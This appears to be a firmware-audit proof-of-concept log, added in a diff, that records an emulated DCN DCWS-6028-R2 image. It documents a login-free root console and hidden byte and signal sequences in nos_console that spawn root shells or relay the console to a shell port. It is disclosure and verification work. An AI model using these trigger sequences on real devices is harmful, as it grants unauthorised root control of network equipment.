@@ -1,0 +1,114 @@
+{
+  "started": "2026-12-29T11:52:09+0800",
+  "command": "qemu-system-arm -name B09-26-poc -machine virt,highmem=off -cpu cortex-a15 -smp 1 -m 512M -nodefaults -display none -no-reboot -monitor none -chardev socket,id=ser0,path=/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/DCN/DCWS-6028-R2__B09-26/poc/emu/run1/serial.sock,server=on,wait=on -serial chardev:ser0 -kernel /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/DCN/DCWS-6028-R2__B09-26/emulation_evidence/virt-be8.uImage -initrd /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/DCN/DCWS-6028-R2__B09-26/_work/verify/root.cpio -append 'console=ttyAMA0,115200 earlycon=pl011,0x09000000 loglevel=4 panic=-1 rootfstype=ramfs rdinit=/init'",
+  "kernel": {
+    "path": "/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/DCN/DCWS-6028-R2__B09-26/emulation_evidence/virt-be8.uImage",
+    "sha256": "888d8906cfc53d1fe877bdeac6ac6173053757c029b016462b2bee5a5803ed8c"
+  },
+  "initrd": {
+    "path": "/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/DCN/DCWS-6028-R2__B09-26/_work/verify/root.cpio",
+    "sha256": "436ec456e2c97e75d9786f95c4be5ea0cd7d721b383948cf0c9e42627df467d8",
+    "bytes": 23198208
+  },
+  "network": "none (-nodefaults, no -netdev/-nic: no NIC is created; 127.0.0.1 inside the guest only)",
+  "serial": "unix socket chardev ser0 (server=on,wait=on), driver = this script",
+  "pid": 505540,
+  "qemu_exit": 0,
+  "stopped_by": "SIGTERM",
+  "elapsed_s": 65.6,
+  "ended": "2026-12-29T11:53:14+0800",
+  "results": [
+    {
+      "step": "1_boot_to_console_root_shell",
+      "ok": true,
+      "secs": 21.8,
+      "detail": "boot reached the busybox shell prompt \"/ # \" on the serial console; no login, password or \"press Enter\" prompt was ever printed (checked the whole boot transcript up to the prompt)",
+      "console_tail": "t module size at run time\ninsmod: can't insert '/lib/modules/interrupt_kernel.ko': invalid module format\n[   18.648135] module (missing .modinfo section or name field): .gnu.linkonce.this_module section size must match the kernel's built struct module size at run time\ninsmod: can't insert '/lib/modules/gpio_kernel.ko': invalid module format\n[   18.660059] module (missing .modinfo section or name field): .gnu.linkonce.this_module section size must match the kernel's built struct module size at run time\ninsmod: can't insert '/lib/modules/cpld_kernel.ko': invalid module format\nreg_map_init fail!\nmknod: /dev/cpld: File exists\ncpld init error!\ncpld init fail:-1!\nmknod: /dev/intdrv: File exists\nbsp_int_init fail!\nbsp interrupt init fail:-1!\nopen /dev/mtd2 fail\nopen /dev/mtd2 fail\ni2c init fail:-1!\nreserved ram open fail!\nreserved ram init fail:-1!\nrecv signal 11, tid 82\n/ # "
+    },
+    {
+      "step": "2_console_shell_is_root_without_login",
+      "ok": true,
+      "secs": 0.4,
+      "detail": "console shell: uid=0 gid=0; inittab line 2 \"console::respawn:-/bin/sh\"; profile starts ./nos and ./nos_console",
+      "console_tail": " pool_workqueue_\n    4     2     0 ?      kworker/0:0-eve\n    5     2     0 ?      kworker/0:0H\n    6     2     0 ?      kworker/u2:0-ev\n    7     2     0 ?      kworker/R-mm_pe\n    8     2     0 ?      ksoftirqd/0\n    9     2     0 ?      kdevtmpfs\n   10     2     0 ?      kworker/R-inet_\n   11     2     0 ?      kworker/0:1\n   12     2     0 ?      oom_reaper\n   13     2     0 ?      kworker/R-write\n   14     2     0 ?      kcompactd0\n   15     2     0 ?      kworker/R-kbloc\n   16     2     0 ?      kswapd0\n   17     2     0 ?      kworker/u2:1-ev\n   18     2     0 ?      kworker/R-mld\n   19     2     0 ?      kworker/R-ipv6_\n   20     2     0 ?      kworker/u2:2-ev\n   74     1    74 204,64 sh\n   82    74    82 204,64 nos\n  105    74   105 204,64 ps\n  106    74   105 204,64 grep\n--\nName:\tsh\nTgid:\t74\nPid:\t74\nPPid:\t1\nUid:\t0\t0\t0\t0\nGid:\t0\t0\t0\t0\nSTEP2_DONE\n/ # "
+    },
+    {
+      "step": "3_nos_console_exits_without_bcm_driver",
+      "ok": true,
+      "secs": 0.2,
+      "detail": "lab note: open(\"/dev/reservedramdrv\") fails in QEMU (Broadcom reserved_ram_kernel.ko cannot load), so the ./nos_console started by /etc/profile exits with -1 (255) and the bare root shell is what the console shows; on the device the driver exists and nos_console keeps running in the foreground",
+      "console_tail": "echo \"nos_pid file: $(cat /tmp/nos_pid 2>&1)\"; ./nos_console; echo \"nos_cons\nole status=$?\"; ls -l /dev/reservedramdrv; echo STEP3\"_DONE\"\nnos_pid file: 82\nnos_console status=255\ncrwxrwxrwx    1 0        0          10, 100 Jan  1 00:00 \u001b[1;35m/dev/reservedramdrv\u001b[0m\nSTEP3_DONE\n/ # "
+    },
+    {
+      "step": "4_lab_driver_node_stand_in",
+      "ok": true,
+      "secs": 0.2,
+      "detail": "LAB STAND-IN (typed at the console, changes no vendor file): /dev/reservedramdrv is replaced by a 1 MiB zero file so that nos_console can open+mmap it as on the device",
+      "console_tail": "rm -f /dev/reservedramdrv; dd if=/dev/zero of=/dev/reservedramdrv bs=1024 co\nunt=1024; ls -l /dev/reservedramdrv; echo STEP4\"_DONE\"\n1024+0 records in\n1024+0 records out\n1048576 bytes (1.0MB) copied, 0.095117 seconds, 10.5MB/s\n-rw-r--r--    1 0        0          1048576 Jan  1 00:00 \u001b[0;0m/dev/reservedramdrv\u001b[0m\nSTEP4_DONE\n/ # "
+    },
+    {
+      "step": "5_ctrl_c_while_nos_console_waits_for_cli",
+      "ok": true,
+      "secs": 6.0,
+      "detail": "Ctrl-C while nos_console waits for the CLI server -> sig_ctrl() (connected flag == 0) -> system(\"/bin/sh\"): nested shell is uid=0 and its parent is nos_console",
+      "console_tail": "./nos_console; echo \"nos_console status=$?\"\n^C/ # echo NESTED_SHELL_AFTER_CTRL_C; id; p=$$; for i in 1 2 3 4 5; do echo \"  pid\n $p = $(cat /proc/$p/comm)\"; p=$(grep PPid: /proc/$p/status | cut -f2); done; ec\nho STEP5\"_DONE\"\nNESTED_SHELL_AFTER_CTRL_C\nuid=0 gid=0\n  pid 117 = sh\n  pid 116 = sh\n  pid 115 = nos_console\n  pid 74 = sh\n  pid 1 = init\nSTEP5_DONE\n/ # "
+    },
+    {
+      "step": "6_lab_listeners_for_tcp_8686_and_tcp_8989",
+      "ok": true,
+      "secs": 3.9,
+      "detail": "LAB STAND-INS (typed at the console, change no vendor file): (1) /etc/passwd root entry because the the busybox inetd of this image refuses to start services without a user database; (2) busybox inetd on tcp/8686 and tcp/8989 running \"dd of=/tmp/*.log\" (this busybox 1.20.2 inetd passes the arguments as argv without the program name, so the first argument repeats the applet name), standing in for the dcnos CLI channel and the local shell port that nos_console connects to (nos itself dies with SIGSEGV in QEMU)",
+      "console_tail": "^C/ # echo \"root::0:0:root:/:/bin/sh\" > /etc/passwd; echo \"8686 stream tcp nowait \nroot /bin/dd dd of=/tmp/fwd.log conv=notrunc\" > /tmp/inetd.conf; echo \"8989 stre\nam tcp nowait root /bin/dd dd of=/tmp/bcm.log conv=notrunc\" >> /tmp/inetd.conf; \ninetd -f -e /tmp/inetd.conf & sleep 2; netstat -lnt; ps -o pid,ppid,comm | grep \n-E \"inetd|nos_console\"; echo STEP6\"_DONE\"\nActive Internet connections (only servers)\nProto Recv-Q Send-Q Local Address           Foreign Address         State       \ntcp        0      0 0.0.0.0:8686            0.0.0.0:*               LISTEN      \ntcp        0      0 0.0.0.0:8989            0.0.0.0:*               LISTEN      \n  115    74 nos_console\n  141   140 inetd\nSTEP6_DONE\n~ # "
+    },
+    {
+      "step": "7_hidden_0x1e_ma_sequence_spawns_root_shell",
+      "ok": true,
+      "secs": 4.0,
+      "detail": "0x1e \"ma\" -> main() calls system(\"/bin/sh\"): nested shell is uid=0 under nos_console; the forward log holds \"hello\\n\" and 0x1e \"xyz\" but not 0x1e \"ma\"",
+      "console_tail": "~ # echo NESTED_SHELL_AFTER_0x1E_MA; id; p=$$; for i in 1 2 3 4 5; do echo \"  pi\nd $p = $(cat /proc/$p/comm)\"; p=$(grep PPid: /proc/$p/status | cut -f2); done; e\ncho \"-- bytes nos_console forwarded to 127.0.0.1:8686 so far:\"; od -A d -c /tmp/\nfwd.log; echo STEP7\"_DONE\"\nNESTED_SHELL_AFTER_0x1E_MA\nuid=0(root) gid=0\n  pid 148 = sh\n  pid 147 = sh\n  pid 115 = nos_console\n  pid 74 = sh\n  pid 1 = init\n-- bytes nos_console forwarded to 127.0.0.1:8686 so far:\n0000000  \\n  \\0   h   e   l   l   o  \\n 036   x   y   z\n0000012\nSTEP7_DONE\n~ # "
+    },
+    {
+      "step": "8_signal_sequence_control_without_3s_tick",
+      "ok": true,
+      "secs": 4.8,
+      "detail": "CONTROL: ^C ^Z ^C ^C ^Z typed in quick succession did NOT spawn a shell; \"id\" was forwarded to tcp/8686",
+      "console_tail": ""
+    },
+    {
+      "step": "9_signal_backdoor_sequence_spawns_root_shell",
+      "ok": true,
+      "secs": 7.1,
+      "detail": "^C ^Z (3 s idle tick) ^C ^C ^Z -> sig_ctrl() calls system(\"/bin/sh\") after backdoor_key {3,29,29,32,35,61} matched: nested shell is uid=0 under nos_console (step 11 shows that the first five signals were forwarded as 03 1a 00 03 03 and the sixth one spawned the shell)",
+      "console_tail": "~ # echo NESTED_SHELL_AFTER_SIGNAL_SEQUENCE; id; p=$$; for i in 1 2 3 4 5; do ec\nho \"  pid $p = $(cat /proc/$p/comm)\"; p=$(grep PPid: /proc/$p/status | cut -f2);\n done; echo STEP9\"_DONE\"\nNESTED_SHELL_AFTER_SIGNAL_SEQUENCE\nuid=0(root) gid=0\n  pid 172 = sh\n  pid 171 = sh\n  pid 115 = nos_console\n  pid 74 = sh\n  pid 1 = init\nSTEP9_DONE\n~ # "
+    },
+    {
+      "step": "10_hidden_0x1e_bcm_relays_console_to_tcp_8989",
+      "ok": true,
+      "secs": 5.0,
+      "detail": "0x1e \"bcm\" -> dcn_bcm_shell() connected to 127.0.0.1:8989 and relayed the typed line (dumped in step 11)",
+      "console_tail": ""
+    },
+    {
+      "step": "11_hidden_0x1e_lsh_terminates_nos_console_and_dumps_logs",
+      "ok": true,
+      "secs": 1.3,
+      "detail": "0x1e \"lsh\" -> nos_console restores the tty, closes the CLI socket and returns -1 (status 255): back in the console root shell. tcp/8686 log = plain keys, \"a 03 1a 03 03 1a\" (control), \"a 03 1a 00 03 03\" (backdoor, 6th signal not forwarded), \"1e b c m\"; neither \"1e m a\" nor \"1e l s h\" ever reached the socket; tcp/8989 log = 0a + the line typed during the relay + \"t\" of \"1e exit\"",
+      "console_tail": "nos_console status=255\n~ # echo \"-- bytes forwarded to 127.0.0.1:8686 (stand-in for the dcnos CLI chann\nel):\"; od -A d -c /tmp/fwd.log; echo \"-- bytes relayed to 127.0.0.1:8989 (stand-\nin for the local shell port):\"; od -A d -c /tmp/bcm.log; ps -o pid,ppid,comm | g\nrep -E \"inetd|nos_console|dd\"; echo; id; echo STEP11\"_DONE\"\n-- bytes forwarded to 127.0.0.1:8686 (stand-in for the dcnos CLI channel):\n0000000  \\n  \\0   h   e   l   l   o  \\n 036   x   y   z       a 003 032\n0000016 003 003 032  \\0   i   d  \\n   a 003 032  \\0 003 003  \\0  \\0 036\n0000032   b   c   m  \\0\n0000036\n-- bytes relayed to 127.0.0.1:8989 (stand-in for the local shell port):\n0000000  \\n   r   e   l   a   y   -   t   e   s   t   -   f   r   o   m\n0000016   -   c   o   n   s   o   l   e  \\n   t\n0000026\n    2     0 kthreadd\n  141     1 inetd\n  146   141 dd\n\nuid=0(root) gid=0\nSTEP11_DONE\n~ # "
+    }
+  ],
+  "steps_ok": [
+    "1_boot_to_console_root_shell",
+    "2_console_shell_is_root_without_login",
+    "3_nos_console_exits_without_bcm_driver",
+    "4_lab_driver_node_stand_in",
+    "5_ctrl_c_while_nos_console_waits_for_cli",
+    "6_lab_listeners_for_tcp_8686_and_tcp_8989",
+    "7_hidden_0x1e_ma_sequence_spawns_root_shell",
+    "8_signal_sequence_control_without_3s_tick",
+    "9_signal_backdoor_sequence_spawns_root_shell",
+    "10_hidden_0x1e_bcm_relays_console_to_tcp_8989",
+    "11_hidden_0x1e_lsh_terminates_nos_console_and_dumps_logs"
+  ],
+  "steps_failed": [],
+  "leftover_vms": []
+}
